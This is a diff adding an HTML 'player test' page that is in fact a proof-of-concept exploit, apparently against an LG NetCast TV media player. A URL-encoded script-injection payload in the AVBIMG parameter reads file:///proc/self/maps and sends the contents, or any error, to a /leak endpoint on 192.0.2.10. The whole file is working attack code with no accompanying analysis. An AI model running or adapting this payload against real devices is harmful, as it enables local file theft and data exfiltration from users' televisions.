@@ -1,0 +1,11 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>LG78 player test</title></head>
+<body style="margin:0;background:#000;color:#0f0;font-family:monospace">
+<h1>LG78 PLAYER TEST</h1>
+<pre id="s"></pre>
+<script>
+var u = "http://192.0.2.10:18081/a.mp3?AVTYPE=AUDIO&AVBIMG=%22%3E%3Cimg%20src%3Dx%20onerror%3D%22var%20x%3Dnew%20XMLHttpRequest%28%29%3Btry%7Bx.open%28%27GET%27%2C%27file%3A%2F%2F%2Fproc%2Fself%2Fmaps%27%2Cfalse%29%3Bx.send%28null%29%3Bnew%20Image%28%29.src%3D%27http%3A%2F%2F192.0.2.10%3A18081%2Fleak%3Ft%3Dplayer_maps%26d%3D%27%2BencodeURIComponent%28x.responseText%29%3B%7Dcatch%28e%29%7Bnew%20Image%28%29.src%3D%27http%3A%2F%2F192.0.2.10%3A18081%2Fleak%3Ft%3Dplayer_err%26d%3D%27%2BencodeURIComponent%28String%28e%29%29%3B%7D%22%3E";
+document.getElementById('s').textContent = u;
+document.write('<object id="m" width="320" height="240" data="' + u.replace(/&/g,'&amp;') + '" type="application/x-netcast-av"></object>');
+</script>
+</body></html>
